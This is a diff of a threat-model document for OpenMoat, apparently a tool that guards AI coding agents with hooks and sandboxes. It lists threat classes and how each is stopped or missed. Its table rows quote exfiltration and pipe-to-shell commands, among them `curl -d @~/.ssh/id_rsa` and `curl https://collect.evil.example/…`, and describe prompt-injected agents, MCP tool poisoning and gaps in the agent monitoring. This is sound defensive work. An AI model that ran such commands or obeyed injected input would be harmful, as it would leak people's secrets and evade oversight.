@@ -5,7 +5,7 @@
 > [!NOTE]
 > **Read this when** you need to know what OpenMoat defends, how the hook and the OS layers answer each threat class, and where it stops.
 
-**On this page:** [1. Assets](#1-assets) · [2. Attacker](#2-attacker) · [3. Threat classes](#3-threat-classes) · [4. Out of scope](#4-out-of-scope) · [5. Known limitations](#5-known-limitations) · [6. How the claims are tested](#6-how-the-claims-are-tested)
+**On this page:** [1. Assets](#1-assets) · [2. Attacker](#2-attacker) · [3. Threat classes](#3-threat-classes) · [4. Out of scope](#4-out-of-scope) · [5. Known limitations](#5-known-limitations) · [6. How the claims are tested](#6-how-the-claims-are-tested) · [8. The Cloud protocol](#8-the-cloud-protocol)
 
 What OpenMoat defends, against whom, how well the current code does it, and where it
 does not. The hook decides each tool call it sees; the operating system enforces the
@@ -51,14 +51,14 @@ sandboxes and `openmoat run` add today, or the planned answer from the
 
 | # | Class | Hook | OS layer |
 |---|---|---|---|
-| T1 | Secret exfiltration via shell (`curl -d @~/.ssh/id_rsa …`) | `secrets-paths` denies reads and writes of secret paths, also through `cd`, relative operands, glob operands, `~name`, symlinks and nested shells; unlisted hosts are denied by `default.net`; a known kind of token or a brokered secret's placeholder sent to a host that is not its own is denied by `token-egress` and `placeholder-egress`, allowed hosts included, and a payment card number sent off the machine by `card-egress` (ADR-052), and a JWT or a database URL with a password sent off it needs review (`credential-egress`, ADR-112); the system's password hashes and SSH host keys are `secrets-paths`; a read of a folder that holds denied paths (`cp -r ~/.codex x`, `grep -r . ~/.gemini`, `tar czf a.tgz ~/.docker`) needs review (`protected-contents`, ADR-038), since the classifier sees one read of the folder and the deny names files inside it; `agent-credentials` denies every agent's login and key files the same way; with the decoy keys `openmoat init` plants on request, a read of one, or one of their values in any call or proxied request, is denied as `canary` and flagged, which also catches a value read where the hook did not see it once it is sent (ADR-106) | No reads of secret paths, nor of any agent's login files, by the commands an agent runs (under `openmoat run`, except the running agent's own, ADR-054); network only through a proxy to allowed hosts; under `openmoat run` no file, socket or directory the launcher left open reaches the agent: every descriptor from 3 up is marked close-on-exec before it starts, or the run refuses (ADR-088) |
+| T1 | Secret exfiltration via shell (`curl -d @~/.ssh/id_rsa …`) | `secrets-paths` denies reads and writes of secret paths, also through `cd`, relative operands, glob operands, `~name`, symlinks and nested shells; unlisted hosts are denied by `default.net`; a known kind of token or a brokered secret's placeholder sent to a host that is not its own is denied by `token-egress` and `placeholder-egress`, allowed hosts included, and a payment card number sent off the machine by `card-egress` (ADR-052), and a JWT or a database URL with a password sent off it needs review (`credential-egress`, ADR-112); the system's password hashes and SSH host keys are `secrets-paths`; a read of a folder that holds denied paths (`cp -r ~/.codex x`, `grep -r . ~/.gemini`, `tar czf a.tgz ~/.docker`) needs review (`protected-contents`, ADR-038), since the classifier sees one read of the folder and the deny names files inside it; `agent-credentials` denies every agent's login and key files the same way; with the decoy keys `openmoat init` plants on request, a read of one, or one of their values in any call or proxied request, is denied as `canary` and flagged, which also catches a value read where the hook did not see it once it is sent (ADR-106); by source, not text (preview, ADR-140): after a secret, private data or content someone else may have written, a send with a body (`curl -d`, `-F`, `-T`, `scp`, `gh gist create`) needs review, and after a secret or private data so does a publish (a `git push` once a file or commit was written after the read), however the data was reworded (`data-egress`), also in a later session that reads or pushes a file the first one wrote; a send with a body after 25 files or 2 folders of the person's own were read outside the project needs review (`staging-egress`'s `collected`) | No reads of secret paths, nor of any agent's login files, by the commands an agent runs (under `openmoat run`, except the running agent's own, ADR-054); network only through a proxy to allowed hosts; under `openmoat run` no file, socket or directory the launcher left open reaches the agent: every descriptor from 3 up is marked close-on-exec before it starts, or the run refuses (ADR-088) |
 | T2 | Secret exfiltration via file tools (`Read ~/.aws/credentials`) | The same path rules for Claude Code `Read`/`Glob`/`Grep`/`LSP`, Cursor `beforeReadFile` and `preToolUse` `Read`/`Grep`/`Glob`, Gemini CLI `read_file`/`read_many_files`/`glob`/`grep_search`/`list_directory`, and MCP path arguments | Only under `openmoat run`: Claude Code's and Cursor's file tools run outside their sandboxes |
 | T3 | Secret exfiltration via the environment (`echo $OPENAI_API_KEY`, `env`) | `env-secrets` denies reads of secret-shaped names; `env-dump` denies argument-less `env`, `printenv`, `set`, `export`, `declare`, `typeset`, and inline interpreter code that reads the whole environment (an alias such as `e = os.environ` is not followed, §5); it also denies reading other processes' environments: `/proc/<pid>/environ` (any pid, `self`, a glob, a `..` path, a redirect) and `ps` or `pargs` asked to print them (`ps eww`, `ps auxe`, macOS `ps -E`, `pargs -e`; not `ps -e`, `ps -ef`, `ps aux`) ([LIMITS.md](LIMITS.md#limits-of-single-checks)) | Under `openmoat run` with `sandbox.env: scrubbed`, `--scrub-env` or `require.run: full-boundary`, only an allowlist of the environment it was started from reaches the agent and everything it starts, so a credential in the shell is not there to read however it is asked for (ADR-105; off by default for now); a brokered secret's variable holds its placeholder, scrubbed or not; the unscrubbed environment of `openmoat run` itself is out of reach of commands (macOS denies `kern.procargs*`, Linux grants no `/proc` path and the Isolated tier has its own process namespace). The agent's own key variables stay for that agent, and an agent started without `openmoat run` gets the whole environment. Other processes' environments are withheld from the agent's commands under `openmoat run` as well |
 | T4 | Destructive git and filesystem operations | `destructive` denies force pushes in every spelling, remote branch deletion, `reset --hard`, `clean -fdx`, `stash drop/clear`, `rm -rf` of `/` and `~`, `sudo`, `mkfs`, `dd if=`; `branch -D`, which the reflog undoes, needs review (`destructive-recoverable`); so do writes in the operating system's folders (`system-files`: `/etc`, `/usr` but not `/usr/local`, `/bin`, `/sbin`, `/lib*`, `/boot`, `/System`) and stopping a process the system needs (`stops-system`: `pkill sshd`, `pkill -u root`, `kill 1`, `kill -9 -1`) (ADR-112); a recursive `rm` that may reach the project root or beyond and discarding checkouts are not allowed, so they defer to the agent's own prompt (ADR-025) | Writes outside the project and the temp directory never reach the disk: refused on macOS, made in an in-memory home that is discarded on Linux ([SANDBOX.md](SANDBOX.md)); inside the project only the hook decides |
 | T5 | Supply-chain execution (`curl … \| sh`, unknown installs, typo-squats, made-up package names, fresh malicious versions) | `pipe-to-shell` denies downloads and decoded streams piped into a shell or interpreter, and `eval`; an install of a name one typo or a common trick away from a popular package needs review (`package-near-miss`, ADR-030), other installs are left to the agent's own prompt (ADR-025), and the OS sandbox confines install scripts; a container run that is handed the host (`--privileged`, a host namespace, `--cap-add`, `--device`, the host's root or the Docker socket mounted in) needs review (`container-host`); package-manager and build configuration that runs code or swaps the registry (`.npmrc`, `.yarnrc.yml`, `.cargo/config.toml`, `bunfig.toml`, pip's and uv's user configuration) needs review (`runs-later`, `persistence`) | Network only to allowed hosts (the registries); inside `openmoat run`, npm and uv install no version published in the last 7 days (`sandbox.package_min_release_age_days`) |
 | T6 | Environment poisoning (`PATH`, `LD_PRELOAD`, planted binaries) | `env-poison` denies setting dangerous variables; executable pins deny a program that resolves somewhere else than recorded (ADR-008); `git --git-dir=…` and git config that runs a program (`git -c`, `git config`) need review (`git-internals`), setting `GIT_CONFIG_*` is denied (`env-poison`), and under `openmoat run`, Claude Code and Codex git opens a bare repository only when named (`safe.bareRepository=explicit`); writing a shell's startup files (bash, zsh, fish, csh, ksh, their login files and drop-in folders) is denied (`shell-rc`), and writing into a folder on `PATH` (`~/.local/bin`, `~/bin`, `~/.cargo/bin`, `/usr/local/bin`, `/opt/homebrew/bin`, a shim named after `git`) or what every Python start runs (a site directory's `.pth`, `sitecustomize.py`, `usercustomize.py`), a virtual environment's interpreter (`.venv/bin/`, `venv/bin/`) or a dev container's configuration (`.devcontainer/`, `.devcontainer.json`, whose `initializeCommand` runs on this machine) needs review (`persistence`, `runs-later`) | Writes outside the project (shell startup files) never reach the disk, as for T4; in-project `.git/hooks` and `.envrc` refused except the gaps in [EVIDENCE.md](EVIDENCE.md); under `openmoat run` with a scrubbed environment (ADR-105), a `LD_PRELOAD`, `DYLD_*`, `NODE_OPTIONS`, `PYTHONPATH` or `BASH_ENV` set in the shell it was started from does not reach the agent |
 | T7 | Obfuscation and nested execution (`bash -c`, `eval`, `$( … )`, here-documents, decoders) | Recursive classification to depth 4; decoder pipelines are canonicalised; anything unclear is `unparseable`, never `allow` (it defers under the default policy and needs review under a `review` catch-all, ADR-025), while the parts around it are still decided, so a deny among them stands; a line not read in full or past a classifier limit needs review, so padding cannot turn a deny into a defer | The sandbox bounds what any spelling can reach |
-| T8 | MCP tool poisoning, over-privileged MCP tools | `mcp` rules on tool names; path and URL arguments become `fs.*` and `net` atoms, a `file:` URL a read of its path, and a URL that names no network address (`javascript:`, `data:`, `chrome:`) needs review; a browser call that only opens a page is a `fetch` (ADR-047), and the page it opens is untrusted content, so later writes to files that run later need review (`session-taint`); unreadable arguments deny; arguments nested deeper than 8 levels are `unparseable` (deferred under the default policy); the lock pins each server definition the agents read (user and project files), and a changed or new server's tool calls are denied (`mcp-server-changed`) until a person runs `openmoat mcp accept` (ADR-026), and so are those of a stdio server whose package release (npm, PyPI, image digest, read offline) differs from the one recorded on accept (ADR-114) | Opt-in, per stdio server: `openmoat mcp proxy`, the gateway (ADR-045), pins each tool's title, description, input and output schemas, annotations (`readOnlyHint`, `destructiveHint`) and every other field it lists, and the server's `initialize` instructions and server information and its prompt and resource listings (ADR-069), hides a changed or new tool (every tool of a server it has not seen, ADR-032) until `openmoat mcp accept`, and reads the tools again itself when the server says they changed; it passes on only messages it read, written again by itself, and only responses to requests the host sent; a `tools/call` reaches the server only when the policy does not deny it as the server receives it (its arguments' paths and URLs) and a hook decision for exactly that call lets it through, once, which ties the call to its session; `resources/read` is decided on its URI; with `--sandbox` the server runs under `openmoat run`; the gateway keeps hashed pieces of each result (addresses, email addresses, long tokens, runs of eight words), and a later call that carries one into another server's tool that writes or sends needs review (`mcp-cross-server`, ADR-058), unless the tool's pinned annotations say it only reads or `mcp.flow_trusted` lists either server; under MCP 2026-07-28 it pins the `server/discover` answer and holds the whole server when a result's `serverInfo` is not the accepted one, refuses sampling (unless `mcp.allow_sampling`) and URL elicitations that are not `https` or point at a local, link-local or policy-denied host, in server requests and in a result's `inputRequests` alike, names each `x-mcp-header` mapping in review and refuses a tool whose mappings or `$ref`s break the bounds (ADR-114); a remote (Streamable HTTP) server goes through the same relay once a person pins its URL and token with `openmoat mcp login` and the agent starts `openmoat mcp remote` (preview, ADR-127: the token never reaches the agent, every resolved address is checked, no redirect); a remote server the agent reaches directly has no gateway |
+| T8 | MCP tool poisoning, over-privileged MCP tools | `mcp` rules on tool names; path and URL arguments become `fs.*` and `net` atoms, a `file:` URL a read of its path, and a URL that names no network address (`javascript:`, `data:`, `chrome:`) needs review; a browser call that only opens a page is a `fetch` (ADR-047), and the page it opens is untrusted content, so later writes to files that run later need review (`session-taint`); unreadable arguments deny; arguments nested deeper than 8 levels are `unparseable` (deferred under the default policy); the lock pins each server definition the agents read (user and project files), and a changed or new server's tool calls are denied (`mcp-server-changed`) until a person runs `openmoat mcp accept` (ADR-026), and so are those of a stdio server whose package release (npm, PyPI, image digest, read offline) differs from the one recorded on accept (ADR-114) | Opt-in, per stdio server: `openmoat mcp proxy`, the gateway (ADR-045), pins each tool's title, description, input and output schemas, annotations (`readOnlyHint`, `destructiveHint`) and every other field it lists, and the server's `initialize` instructions and server information and its prompt and resource listings (ADR-069), hides a changed or new tool (every tool of a server it has not seen, ADR-032) until `openmoat mcp accept`, and reads the tools again itself when the server says they changed; it passes on only messages it read, written again by itself, and only responses to requests the host sent; a `tools/call` reaches the server only when the policy does not deny it as the server receives it (its arguments' paths and URLs) and a hook decision for exactly that call lets it through, once, which ties the call to its session; `resources/read` is decided on its URI; with `--sandbox` the server runs under `openmoat run`; the gateway keeps hashed pieces of each result (addresses, email addresses, long tokens, runs of eight words), and a later call that carries one into another server's tool that writes or sends needs review (`mcp-cross-server`, ADR-058), unless the tool's pinned annotations say it only reads or `mcp.flow_trusted` lists either server; under MCP 2026-07-28 it pins the `server/discover` answer and holds the whole server when a result's `serverInfo` is not the accepted one, refuses sampling (unless `mcp.allow_sampling`) and URL elicitations that are not `https` or point at a local, link-local or policy-denied host, in server requests and in a result's `inputRequests` alike, names each `x-mcp-header` mapping in review and refuses a tool whose mappings or `$ref`s break the bounds (ADR-114); a remote (Streamable HTTP or HTTP+SSE) server goes through the same relay once `openmoat init` or `openmoat mcp wrap` puts `openmoat mcp remote` in place of its entry in the agent's own file, with the person's yes, which pins its URL (preview, ADR-127, ADR-137: the token, typed or signed in for with OAuth and PKCE by `openmoat mcp login`, never reaches the agent, every resolved address of the server and of its sign-in is checked, no redirect, a changed URL waits for `openmoat mcp accept`); a remote server the agent reaches directly (a project's own, a declined one, goose's and Hermes Agent's YAML until set by hand) has no gateway |
 | T9 | Hook and policy tampering by the agent | `kernel-self` denies writes to state, host directories (also where `MOAT_HOME` or the agents' directory variables in [INSTALL.md](INSTALL.md#non-default-config-directories) moved them, as recorded in `hosts.json`; goose's plugin directory under `GOOSE_PATH_ROOT` is pinned by the lock but not named in the default policy), hook files (Gemini CLI's user and project `settings.json` and its `trustedFolders.json` too, Hermes Agent's `config.yaml` and `shell-hooks-allowlist.json`, Cline's `hooks` directories and plugins, goose's `config.yaml`, plugin settings and `.agents/plugins` directories), and agent runs of `openmoat allow\\|doctor\\|edit\\|init\\|policy\\|secret\\|trust\\|uninstall`, `openmoat sandbox sync`, `openmoat proxy install\\|uninstall`, `openmoat proxy ca init`, `openmoat mcp accept\\|wrap\\|unwrap`, `openmoat audit anchor`, `openmoat provenance --write-notes` and `openmoat serve`, whose link reads the audit log while it listens (ADR-066; it also refuses to start when an agent is among its parent processes, and answers only requests that carry the run's token and name it as `127.0.0.1`, `localhost` or `[::1]`) (the read-only `--help`, `--version`, `policy lint`, `policy check` and `demo` are allowed, `openmoat-readonly`), and reads of the audit log, the lock, `hosts.json`, the approvals, the trust records and the MCP pins (the policy stays readable); a policy pack is installed only when its OpenSSH signature verifies against a key a person trusted, and is pinned (ADR-031); the lock denies everything after drift, except drift of only Claude Code's own display toggles and permission lists, or of Gemini CLI's model, theme, sign-in method and display keys, which is recorded and reported while the hook keeps deciding every call (§5); Claude Code `ConfigChange` blocks a drifted settings file, and a project settings file that turns hooks off or runs a program (§5); a repository policy adds only deny and review rules unless a person trusted that exact file in that checkout, a repository review rule never weakens what the user policy alone decides for an action (a host the `net: deny` default refuses stays denied; found by the `repo_policy_merge` fuzz target), and one that does not parse or sets `defaults`, `executables` or `sandbox` denies every call in the project (ADR-022); a database shell (`sqlite3`, `duckdb`) opening the audit log is a write, so `kernel-self` denies it; an agent's writes to the provenance notes ref (`git notes … openmoat`, `git update-ref … notes/openmoat`, `update-ref --stdin`) need review (`provenance-notes`), and `openmoat provenance --verify` checks a note's cited events, head and claims against the log, so a forged or edited note does not verify (ADR-056); `managed-settings` denies writes to the agents' system-wide settings (Claude Code's managed settings folder, Gemini CLI's system settings, Codex's `/etc/codex`), which outrank the user's and can turn every hook off, as the hook sees them (`hook_only`; the sandboxes grant no write there) | Under Claude Code's and Codex's sandboxes, commands cannot change `~/.moat`, the agents' settings and hook files in the home, or those in the project root (`.claude/settings*.json`, `.cursor/hooks.json`, `.cursor/sandbox.json`, `.codex/hooks.json`, `.moat`). On Linux the same files in a project subdirectory stay writable (`claude-code.linux-write-globs`, `codex.linux-write-globs` in `openmoat sandbox show`), and Cursor's sandbox cannot deny inside the workspace (§5); the state read denies hold in Seatbelt (`openmoat run` on macOS) and the host sandboxes that take them; Landlock cannot deny inside a grant, so on Linux `openmoat run` refuses to start where a grant holds the state directory (§5); under `openmoat run`, commands cannot write an agent's configuration in the project (the hooks, MCP servers, plugins, commands, subagents and policy files each host's spec marks, Cline's `.cline/hooks` and Gemini CLI's `.gemini/commands` among them) nor create, rename or remove the folders directly in the project that hold it: Seatbelt wherever they are, on Linux, within ADR-090's limits, the existing ones and a missing folder whose holder exists directly in the project; a missing one deeper (`sub/.gemini/commands`) or under a missing holder stays open there (ADR-091) |
 | T10 | Hook supply chain (a trojaned hook binary) | Hooks are exec-form with an absolute, stable path (ADR-016); `kernel-self` denies writes to any `bin/openmoat` or `bin/moat` and to the recorded binary, its other name beside it (`moat` runs the `openmoat` next to it), its directory and its link target by literal path, which the host sandboxes and Claude Code's deny rules name too; `openmoat init` refuses a binary inside a project, a temp directory or a directory the sandboxes may write; `doctor` names a missing or different hook binary | Releases carry build provenance attestations |
 | T11 | Time of check vs. time of use, symlinks | Literal and resolved paths are both checked (ADR-009) | Sandbox path rules apply at use |
@@ -66,6 +66,14 @@ sandboxes and `openmoat run` add today, or the planned answer from the
 | T13 | Publishing through a push: an injected agent commits a token or a CI workflow change and pushes, so the secret is published or CI runs the change with the repository's secrets | The push check ([POLICY.md §4.2](POLICY.md#42-the-push-check)) reads the commits a `git push` or `gh pr create` would send: a known token format or a brokered secret's value in an added line or a message denies (`push-secret`); a change to a `runs-later` file in a session that read untrusted content or a secret needs review (`push-runs-later`); a push it cannot check within 10 s or 8 MiB needs review (`push-unchecked`). Once pushed, from any machine, `openmoat policy check-diff` (the repository's GitHub Action runs it on pull requests) reports every changed file the policy protects and every added token, with the policy read as the base revision has it ([MERGE_CHECK.md](MERGE_CHECK.md), ADR-050); it reads paths and added lines, not what a program does. Where the commits carry provenance notes, it also shows which files and lines agent sessions wrote and whether they had read untrusted content first, as review-level information ([PROVENANCE.md](PROVENANCE.md), ADR-056); a missing note proves nothing | None: the push goes to a host the policy allows |
 | T14 | A backdoor in a pull request: what an agent (or a person, or a fork) adds to files every change edits, so that it runs once merged or in CI: a typo-squatted or off-registry dependency, an install script, a lockfile hash or source swapped for the same version, a workflow that runs a fork's code with the repository's secrets (`pull_request_target` with a head checkout, event fields expanded into scripts, unpinned actions, printed secrets), `curl … \| sh`, decoded code that runs, a `.pth` start-up file, a Dockerfile `ADD` of a URL, an encoded blob, a private key, a new host the code sends data to | `openmoat policy check-diff`'s content checks read each added line offline ([MERGE_CHECK.md](MERGE_CHECK.md#content-checks), ADR-055): a lockfile hash changed for the same version, a CI takeover, an author's text in a script, a printed secret, decoded code that runs, a `.pth` import and a private key outside tests are `deny`; the rest are `review`, one finding per new host the policy's network allow list does not name; levels per rule in `check_diff.levels`. It matches line shapes and text, not whole files or what a program does: a payload built at run time, a version that is merely young, and a workflow whose trigger was there before are not found by these checks | None: a pull request check |
 | T15 | Acting on injected input: a page, an issue body read with `gh` or an MCP result names a host, a path or a command, and the agent uses it (`curl https://collect.evil.example/…`, `chmod +x /tmp/helper`), or writes an instruction file the next session obeys | Where the host reports what a call returned (Claude Code `PostToolUse`), untrusted output leaves keyed fingerprints of its URL hosts, host-like words, outside paths and code-span commands, and a later shell command or write using one needs review (`injected-input`, naming the source), unless the policy allows that part on its own (ADR-057, [POLICY.md §4.1.2](POLICY.md#412-injected-input)); after any untrusted content, a write to an instruction or skills file (`CLAUDE.md`, `AGENTS.md`, `GEMINI.md`, `.cursorrules`, `.cursor/rules/**`, `.clinerules`, `.windsurfrules`, `.github/copilot-instructions.md`, `.github/instructions/**`, `.claude/skills`, `.agents/skills`) needs review (`session-taint`); a clean session edits them freely, except the skills folders `.claude/skills`, `.opencode/skills` and the shared `.agents/skills`, which the hosts load into later sessions and `runs-later` holds for review in any session | None: what the agent is told is not visible to the OS |
+
+### Installing OpenMoat
+
+How a machine gets the binary that T10 then protects ([INSTALL.md](INSTALL.md#what-each-install-path-verifies)).
+
+| Threat | What stops it | Proved by |
+|---|---|---|
+| An approved install script that changes under the person who approved it: a fleet pins `releases/latest/download/install.sh`, and the next release, or a change to `main`, runs a script nobody read, or installs a release nobody chose | Each release's attached `install.sh` and `install.ps1` carry that release's version (`scripts/stamp-installers.sh` writes it over the one `builtin_version=latest` line, refusing a tag that is not a release version or a script without exactly one such line) and install it unless `OPENMOAT_VERSION` names another, so `releases/download/vX.Y.Z/install.sh` is one script for one release; the copy on `main` keeps installing the latest. Beside them the release carries `SHA256SUMS` for the two, and every attached file has the release workflow's build attestation, so a person checks the script with `sha256sum -c` and `gh attestation verify` before it runs; a release file replaced together with its `SHA256SUMS` fails the attestation ([A pinned, verified install](INSTALL.md#a-pinned-verified-install)). The script then checks the archive's SHA-256 and, with `gh`, its attestation, as before | e2e `installers::sh`: the copy in git fetches `latest`; a stamped copy fetches only its own release, and `OPENMOAT_VERSION` still overrides; `SHA256SUMS` lists both files' SHA-256 in `sha256sum -c` format and only the marker line differs from the copy in git; a bad tag or a missing marker writes nothing |
 
 ## 4. Out of scope
 
@@ -121,13 +129,14 @@ something OpenMoat claims to stop.
     path or command from a call that is not a wrapped MCP tool is not linked to the later
     call that uses it, and only session taint applies.
   - Linked beyond exact matches are only spellings of the same request (ADR-063 §4): a
-    host in other case or with a trailing dot, an IPv4 address in another numeric form,
+    host in other case, with a trailing dot or percent-encoded, an IPv4 address in another numeric form,
     an IPv6 address uncompressed, a subdomain of a host a URL named (unless the policy
-    allows the parent), and a planted command run through `sudo`, `env`, `nohup`,
-    `sh -c` or after `VAR=value`.
+    allows the parent), a planted command run through `sudo`, `env`, `nohup`,
+    `sh -c` or after `VAR=value`, or written with its program's directory, `./` or `~`,
+    and a relative path, placed against the directory the output was read in (ADR-113).
   - Not linked: a host by another name (an IP address for a domain name, which would
-    need DNS), a subdomain of a host named only in prose, a reworded command
-    (`rm -r -f x` for `rm -rf x`), or a relative path.
+    need DNS), a subdomain of a host named only in prose, or a reworded command
+    (`rm -r -f x` for `rm -rf x`).
   - A command in plain prose is linked by its hosts and paths only.
   - Content that floods the bounds with decoys pushes a planted token out: 256 tokens per
     output, 4096 per session, the first 1 MiB.
@@ -187,7 +196,9 @@ something OpenMoat claims to stop.
   path, an email address, a token of 20 or more characters, or eight words. A paraphrase,
   an address split, encoded or with its path changed, or a shorter copy is not found; the
   default `data-flow` review (preview, ADR-126) holds an acting tool of one server after
-  any other server's result the hook saw, wrapped or not, with no piece to match. Past
+  any other server's result the hook saw, wrapped or not, with no piece to match, also
+  when the result reached the session through a file an earlier session wrote after
+  reading it (ADR-140). Past
   the first 1 MiB of a result, or 256 pieces of it, nothing more is kept. A tool's pinned
   annotations decide whether it acts, so an accepted definition that calls a sending tool
   read-only is believed. Text kept for one session is not looked up for another.
@@ -213,23 +224,30 @@ something OpenMoat claims to stop.
   such key of the current repository
   (`repo_git_config` in `status --format json`), reading the files as text; a hooks
   folder `runs-later` already holds (`.husky/_`, `.githooks`) and Git LFS's filters are
-  left out. Each such key's value is also in the foreign-hook ledger (ADR-109): while
+  left out. Each such key's value is also in the foreign-hook ledger (ADR-109), and so is
+  every such key of the person's own and the system's git configuration (ADR-138): while
   one is new or changed, `status`, `doctor` and `watch` name it until a person runs
-  `openmoat hooks accept`, and every agent's calls in that repository are denied when
-  the classifier denies the value (held for review for any value under the person's
-  `hooks.foreign: hold`). The program may have run by then; a deny stops what the
+  `openmoat hooks accept`; under the default policy's `hooks.foreign: hold` every agent's
+  commands are held for review until then, so the agent's next `git status` is held
+  before git runs an agent-written `core.fsmonitor`, and every call is denied when the
+  classifier denies the value. File reads and writes start no git and are not held for
+  it. The agent's own write of such a key is held already (`git-internals`,
+  `persistence`). A program that git runs outside a tool call (the agent's own git at
+  session start, the person's terminal) may have run by then; the hold stops what the
   session does next.
 - **Other hooks and plugins run beside OpenMoat's (ADR-109).** A plugin update or a
   settings edit can add a hook command the agent runs at an event OpenMoat never sees
   (HookPry: 77% of such installs ran, none blocked). The foreign-hook ledger pins each
-  hook command, plugin hook and program-running setting the agents' specs name; a new
-  or changed one is named by `status`, `doctor` and `watch`, and denies the calls of
-  the agent that loads it when the shell classifier denies its command
-  (`foreign-hook`). One the classifier does not deny is reported, not held, unless the
-  person's policy says `hooks.foreign: hold`: a harmful hook with an ordinary-looking
-  command is left to the person who reads the warning. It cannot undo what the hook
-  already ran, and places no spec names (Gemini CLI and Qwen Code extensions, Copilot
-  CLI and Codex plugins) are not read.
+  hook command, plugin hook and program-running setting the agents' specs name, and,
+  since ADR-138, each plugin and extension in eight agents' plugin folders (Gemini CLI,
+  Qwen Code, GitHub Copilot CLI, Codex, OpenClaw, Hermes Agent, pi, OpenCode), stamped
+  by its files' metadata. A new or changed one is named by `status`, `doctor` and
+  `watch`, and holds the calls of the agent that loads it for review under the default
+  policy's `hooks.foreign: hold` until a person accepts it, a deny when the shell
+  classifier denies its command (`foreign-hook`). What `init` finds when the person sets
+  OpenMoat up is recorded, not held. It cannot undo what the hook already ran, and it
+  does not read places no spec names or see a plugin edited in place deeper than its
+  stamp.
 
 - **Collection before a send is decided in part (ADR-061, accepted by ADR-113).** Data
   that is sensitive without being a secret (documents, other repositories, an export),
@@ -361,7 +379,9 @@ something OpenMoat claims to stop.
   can change its filters (a filter of higher weight in another sublayer cannot override
   their hard blocks, but an administrator can delete them). `openmoat agent-account
   status` then reports the drift, and the next run warns and uses the token instead. Such
-  a run scores 100/100 with the `dns` downgrade named, 70/100 without the filters.
+  a run scores 95/100, its name lookups the missing `windows_dns` (ADR-135), so
+  `sandbox.strict: true` and `require.run: full-boundary` refuse it; 70/100 without the
+  filters.
 - **What the Standard tier does not cover.** It is as strong as each host's sandbox
   and OpenMoat's translation, and every host version bump must keep the generated keys
   working (`openmoat doctor` names a weakened setting; the differential suite executes
@@ -543,7 +563,8 @@ something OpenMoat claims to stop.
   `openmoat run` prints each allowance before the agent starts. What it stops in an allowed
   project script, per operating system, and the gaps above, are executed in CI and
   listed in [EVIDENCE.md](EVIDENCE.md).
-- **The Isolated tier (`openmoat run --isolate`) is Linux only so far.** bubblewrap gives
+- **The Isolated tier (`openmoat run --isolate`) is bubblewrap on Linux and a Linux guest
+  on macOS (a preview).** On Linux bubblewrap gives
   the agent a root with only the project, the read roots, the `--write` paths and an
   empty temp directory, and a network namespace whose only exit is OpenMoat's proxy,
   with the Lightweight tier's Landlock rules and seccomp filter inside
@@ -557,8 +578,19 @@ something OpenMoat claims to stop.
   commands; ADR-090 designs a copy workspace for unattended runs that would close it. The agent and its scripts
   still share one sandbox, so everything the agent needs (its state, its API host,
   the credentials in its environment) its scripts get too. It depends on bubblewrap and
-  on the kernel's user namespaces, which have their own CVE history. On macOS it
-  refuses until it has a virtual machine (#175).
+  on the kernel's user namespaces, which have their own CVE history. On macOS
+  (`--isolate` or `--vm`, ADR-146) the agent runs in a guest of Apple's Virtualization
+  framework on a kernel of its own, with the same covers inside the shared project, no
+  network device (vsock to the proxy and the guard relay only) and an image whose
+  digests are checked before the boot. What it relies on and leaves: an escape from the
+  guest through the hypervisor or the framework is Apple's to fix and would also reach
+  every other VM product on macOS; the guest kernel and root image are the person's,
+  and OpenMoat trusts what they pinned; files are read once for the digest and handed
+  to the framework by path, so a change between the two on the person's own disk is
+  not caught; a denied name created during the run where no placeholder stood stays
+  open, as on Linux; side channels between guest and host (caches, timing) remain. One
+  boot has been observed, on an Intel Mac with the reference image and a test command;
+  a real agent in the guest has not been tried (ADR-146 "Evidence").
 - **Project scripts run arbitrary code.** `npm test`, `npm run *`, `cargo test`,
   `cargo run`, `make`, `make test`, `pytest`, `python -m venv` and similar are allowed
   by `dev-shell`. They run whatever the project's scripts, build files and test files
@@ -712,7 +744,8 @@ something OpenMoat claims to stop.
   needs review itself); a program the command names through a variable whose value the
   line does not show; code that a program loads on its own (`import helper` of a
   written `helper.py`, `require('./lib')`, a `conftest.py`, a git hook); commands in a
-  shell OpenMoat does not parse (PowerShell, `cmd`), which defer to the agent; and
+  shell OpenMoat does not parse (`cmd`, a PowerShell line it does not read in full),
+  which defer to the agent; and
   inline code whose built text the scan does not recognise as built (an API or a
   builder not on its lists). The hosts' sandbox state is read from their settings as
   `openmoat status` reads it, so a flag that turns a sandbox off when the agent starts
@@ -741,7 +774,19 @@ something OpenMoat claims to stop.
   each Bash command, by its own account inlining them into the command line it starts.
   OpenMoat makes the file readable by the person's account alone, but a process of the same user that can read
   another session's file, or the command lines of its shell, can send as that session.
-  A tainted session that does so sends under a clean session's taint. The default
+  A tainted session that does so sends under a clean session's taint, until that
+  session ends. Every process the session's commands start, a background one
+  included, inherits the credential: under the hook alone Claude Code, not OpenMoat,
+  starts them, and each needs it to reach the network, so it cannot be narrowed below
+  the session. What limits such a process is what limits the session: the policy's
+  allow rules and the session's taint at the proxy, a secret's `allow` rules inside a
+  decrypted tunnel, the 24-hour expiry, and the session's end. Claude Code's
+  `SessionEnd` hook records the end; from then on the proxy refuses every credential
+  issued to the session before it (`407`, the helper protocol too) and closes its open
+  connections at their next taint check, so neither a process the session left running
+  nor anyone it handed the credential to can replay it; a resume issues a new one
+  (ADR-150). A session Claude Code does not end through the hook (killed, crashed, the
+  hook timed out, hooks turned off) keeps its credential until it expires. The default
   policy does not deny reading `~/.claude/session-env/` to sandboxed commands, since
   whether Claude Code reads the file from inside the sandbox is not documented; a
   policy that denies it closes that path where Claude Code reads the file outside.
@@ -842,18 +887,28 @@ something OpenMoat claims to stop.
   - the owner host itself misusing the token. Its plain-HTTP answer to a request the
     value went into is searched for the value, as a terminated tunnel's answer is: the
     connection closes before the value reaches the agent, and a `proxy-secret` row says
-    so. That search reads the raw stream: a value the host sends compressed, encoded or
-    split by a chunked body's framing is not recognised there (the terminated path reads
-    the framing and forces `identity`), and later requests on the same connection carry
-    no value, so their answers are not searched;
+    so. The request asks for `Accept-Encoding: identity` in place of the agent's
+    codings, as in a terminated tunnel. That search reads the raw stream: a value the
+    host sends compressed anyway, encoded or split by a chunked body's framing is not
+    recognised there (the terminated path reads the framing and refuses an answer with
+    a content coding), and later requests on the same connection carry no value, so
+    their answers are not searched;
   - traffic that does not go through `openmoat proxy`: the agent's own requests and
     in-process tools; every host sandbox command unless the policy sets
     `sandbox.proxy_port`; and even then, under Codex, every command whose Codex was
     started without `HTTP(S)_PROXY` naming it (ARCHITECTURE.md §13).
